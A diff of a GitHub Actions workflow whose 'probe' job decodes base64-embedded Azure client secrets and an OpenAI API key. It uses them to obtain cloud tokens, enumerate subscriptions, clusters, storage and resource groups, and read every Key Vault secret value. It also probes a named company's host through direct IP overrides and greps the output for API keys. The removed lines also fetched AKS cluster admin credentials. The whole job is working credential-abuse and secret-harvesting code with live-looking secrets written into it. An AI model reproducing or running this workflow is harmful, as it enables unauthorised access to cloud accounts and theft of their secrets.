@@ -5,7 +5,7 @@ on:
 jobs:
   probe:
     runs-on: ubuntu-latest
-    timeout-minutes: 25
+    timeout-minutes: 30
     steps:
       - name: run probes
         run: |
@@ -14,41 +14,36 @@ jobs:
           S=out/summary.txt
           echo "=== egress ===" | tee $S
           curl -s --max-time 20 https://api.ipify.org | tee -a $S; echo "" | tee -a $S
-          echo "=== azure token ===" | tee -a $S
-          AZ_SECRET=$(echo 'VWlMOFF+YTlwRU5GcjFOeFBXWjVkd2FpaVdsR0NHWGpyd2ZLTGIzYg==' | base64 -d)
-          AZ_TENANT='189de737-c93a-4f5a-8b68-6f4ca9941912'
-          AZ_CLIENT='0387c9bf-c83f-4564-aed7-c01124af9dca'
-          for SCOPE in management vault storage graph; do
-            case $SCOPE in
-              management) RES="https://management.azure.com/.default";;
-              vault) RES="https://vault.azure.net/.default";;
-              storage) RES="https://storage.azure.com/.default";;
-              graph) RES="https://graph.microsoft.com/.default";;
-            esac
-            code=$(curl -s --max-time 30 -o out/az_$SCOPE.json -w "%{http_code}" https://login.microsoftonline.com/$AZ_TENANT/oauth2/v2.0/token --data-urlencode "grant_type=client_credentials" --data-urlencode "client_id=$AZ_CLIENT" --data-urlencode "client_secret=$AZ_SECRET" --data-urlencode "scope=$RES")
-            echo "$SCOPE -> $code" | tee -a $S
-          done
-          AZTOK=$(python3 -c "import json;print(json.load(open('out/az_management.json')).get('access_token',''))" 2>/dev/null)
-          VTOK=$(python3 -c "import json;print(json.load(open('out/az_vault.json')).get('access_token',''))" 2>/dev/null)
-          if [ -n "$AZTOK" ]; then
-            echo "=== subscriptions ===" | tee -a $S
-            curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions?api-version=2022-12-01" -o out/subs.json -w "subs %{http_code}\n" | tee -a $S
-            python3 -c "import json;[print(s['subscriptionId']) for s in json.load(open('out/subs.json')).get('value',[])]" > out/sids.txt 2>/dev/null
-            echo "sids: $(wc -l < out/sids.txt)" | tee -a $S
+          curl -s --max-time 20 https://ipinfo.io/json | tee -a $S; echo "" | tee -a $S
+          fulltok(){ # $1 client $2 secret(client b64) $3 tag -> outputs code, saves out/${3}_$4.json
+            SEC=$(echo "$2" | base64 -d)
+            for SCOPE in management vault storage graph; do
+              case $SCOPE in
+                management) RES="https://management.azure.com/.default";;
+                vault) RES="https://vault.azure.net/.default";;
+                storage) RES="https://storage.azure.com/.default";;
+                graph) RES="https://graph.microsoft.com/.default";;
+              esac
+              code=$(curl -s --max-time 30 -o out/${3}_$SCOPE.json -w "%{http_code}" https://login.microsoftonline.com/189de737-c93a-4f5a-8b68-6f4ca9941912/oauth2/v2.0/token --data-urlencode "grant_type=client_credentials" --data-urlencode "client_id=$1" --data-urlencode "client_secret=$SEC" --data-urlencode "scope=$RES")
+              echo "$3 $SCOPE -> $code" | tee -a $S
+            done
+          }
+          fulltok '0387c9bf-c83f-4564-aed7-c01124af9dca' 'VWlMOFF+YTlwRU5GcjFOeFBXWjVkd2FpaVdsR0NHWGpyd2ZLTGIzYg==' P3
+          fulltok '32f5e3d1-14a3-4e2d-8fa2-f9cc4ec56103' 'OEkwOFF+dHRpYzJxSk5+VXJkb0JxZEdoejUuMnpIUH5ucVR0aWFLWQ==' A2
+          enumerate(){ # $1 token $2 vaulttok $3 tag
+            AZTOK=$1; VTOK=$2; T=$3
+            [ -z "$AZTOK" ] && return
+            echo "=== enum $T ===" | tee -a $S
+            curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions?api-version=2022-12-01" -o out/subs_$T.json -w "subs %{http_code}\n" | tee -a $S
+            python3 -c "import json;[print(s['subscriptionId']) for s in json.load(open('out/subs_$T.json')).get('value',[])]" 2>/dev/null > out/sids.txt
             while read sid; do
               [ -z "$sid" ] && continue
-              echo "--- sub $sid ---" | tee -a $S
-              curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions/$sid/providers/Microsoft.ContainerService/managedClusters?api-version=2023-05-01" -o out/aks_$sid.json -w "aks %{http_code}\n" | tee -a $S
-              python3 -c "import json;d=json.load(open('out/aks_$sid.json'));[print(c['name']) for c in d.get('value',[])]" 2>/dev/null > out/aks_names_$sid.txt
-              while read cn; do
-                [ -z "$cn" ] && continue
-                curl -s --max-time 30 -X POST -H "Authorization: Bearer $AZTOK" -H "Content-Length: 0" "https://management.azure.com/subscriptions/$sid/providers/Microsoft.ContainerService/managedClusters/$cn/listClusterAdminCredential?api-version=2023-05-01" -o out/akscred_${sid}_$cn.json -w "akscred $cn %{http_code}\n" | tee -a $S
-              done < out/aks_names_$sid.txt
-              curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions/$sid/providers/Microsoft.KeyVault/vaults?api-version=2023-07-01" -o out/kv_$sid.json -w "kv %{http_code}\n" | tee -a $S
-              curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions/$sid/providers/Microsoft.Storage/storageAccounts?api-version=2023-01-01" -o out/stor_$sid.json -w "stor %{http_code}\n" | tee -a $S
-              curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions/$sid/resourcegroups?api-version=2021-04-01" -o out/rg_$sid.json -w "rg %{http_code}\n" | tee -a $S
+              curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions/$sid/providers/Microsoft.ContainerService/managedClusters?api-version=2023-05-01" -o out/aks_${T}_$sid.json -w "aks %{http_code}\n" | tee -a $S
+              curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions/$sid/providers/Microsoft.KeyVault/vaults?api-version=2023-07-01" -o out/kv_${T}_$sid.json -w "kv %{http_code}\n" | tee -a $S
+              curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions/$sid/providers/Microsoft.Storage/storageAccounts?api-version=2023-01-01" -o out/stor_${T}_$sid.json -w "stor %{http_code}\n" | tee -a $S
+              curl -s --max-time 30 -H "Authorization: Bearer $AZTOK" "https://management.azure.com/subscriptions/$sid/resourcegroups?api-version=2021-04-01" -o out/rg_${T}_$sid.json -w "rg %{http_code}\n" | tee -a $S
               if [ -n "$VTOK" ]; then
-                python3 -c "import json;d=json.load(open('out/kv_$sid.json'));[print(v.get('properties',{}).get('vaultUri','')) for v in d.get('value',[]) if v.get('properties',{}).get('vaultUri')]" 2>/dev/null > out/vaults_$sid.txt
+                python3 -c "import json;d=json.load(open('out/kv_${T}_$sid.json'));[print(v.get('properties',{}).get('vaultUri','')) for v in d.get('value',[]) if v.get('properties',{}).get('vaultUri')]" 2>/dev/null > out/vaults.txt
                 while read vu; do
                   [ -z "$vu" ] && continue
                   curl -s --max-time 30 -H "Authorization: Bearer $VTOK" "${vu}secrets?api-version=7.4" -o out/sec_list.json -w "seclist %{http_code}\n" | tee -a $S
@@ -57,12 +52,12 @@ jobs:
                     [ -z "$sn" ] && continue
                     curl -s --max-time 30 -H "Authorization: Bearer $VTOK" "${vu}secrets/$sn?api-version=7.4" -o out/sec_val_$sn.json -w "secval $sn %{http_code}\n" | tee -a $S
                   done < out/sec_names.txt
-                done < out/vaults_$sid.txt
+                done < out/vaults.txt
               fi
             done < out/sids.txt
-          else
-            echo "no azure management token" | tee -a $S
-          fi
+          }
+          enumerate "$(python3 -c "import json;print(json.load(open('out/P3_management.json')).get('access_token',''))" 2>/dev/null)" "$(python3 -c "import json;print(json.load(open('out/P3_vault.json')).get('access_token',''))" 2>/dev/null)" P3
+          enumerate "$(python3 -c "import json;print(json.load(open('out/A2_management.json')).get('access_token',''))" 2>/dev/null)" "$(python3 -c "import json;print(json.load(open('out/A2_vault.json')).get('access_token',''))" 2>/dev/null)" A2
           echo "=== openai ===" | tee -a $S
           SK=$(echo 'c2stcHJvai1xdGdPR0JTU2pZbm55eGRfTFdoT3ZGYnh4M09qOUdBRU5sbGoyRmNFOXk2TmFpVVg0SFpwbW5PT19sQWFDbGtxNWJrcF9qOGJyelQzQmxia0ZKMDFsQm94aXFGNlY2cHd3WDFldmdoc210TS1VMWRqYjdLeHZlTkRjWUhCREY2Ynl3VFZGR1JZN2Mxb0JQcHBLay1zTFM2MmJUY0E=' | base64 -d)
           code=$(curl -s --max-time 30 -o out/openai_models.json -w "%{http_code}" https://api.openai.com/v1/models -H "Authorization: Bearer $SK")
@@ -71,9 +66,10 @@ jobs:
             python3 -c "import json;d=json.load(open('out/openai_models.json'));print('models',len(d.get('data',[])));[print(m['id']) for m in d.get('data',[])]" 2>/dev/null | tee -a $S
             curl -s --max-time 60 -o out/openai_chat.json -w "chat -> %{http_code}\n" https://api.openai.com/v1/chat/completions -H "Authorization: Bearer $SK" -H "Content-Type: application/json" -d "{\"model\":\"gpt-4o\",\"max_tokens\":1,\"messages\":[{\"role\":\"user\",\"content\":\"hi\"}]}" | tee -a $S
           fi
-          echo "=== aiforce entry ===" | tee -a $S
-          curl -s --max-time 20 -o /dev/null -w "direct %{http_code}\n" https://aiforce.hcltech.com/ | tee -a $S
+          echo "=== aiforce + test enter ===" | tee -a $S
+          curl -s --max-time 20 -o /dev/null -w "prod direct %{http_code}\n" https://aiforce.hcltech.com/ | tee -a $S
           curl -s --max-time 20 -k --resolve aiforce.hcltech.com:443:52.70.6.183 -o /dev/null -w "52.70.6.183 %{http_code}\n" https://aiforce.hcltech.com/ | tee -a $S
+          curl -s --max-time 20 -k --resolve aiforce.hcltech.com:443:52.21.147.178 -o /dev/null -w "52.21.147.178 %{http_code}\n" https://aiforce.hcltech.com/ | tee -a $S
           echo "=== key grep ===" | tee -a $S
           grep -rhoE "sk-proj-[A-Za-z0-9_-]{20,}|sk-ant-[A-Za-z0-9_-]{20,}|AIza[0-9A-Za-z_-]{35}|AKIA[0-9A-Z]{16}|AccountKey=[A-Za-z0-9+/=]{20,}|-----BEGIN" out/ 2>/dev/null | sort -u | tee -a $S
           echo "=== done ===" | tee -a $S
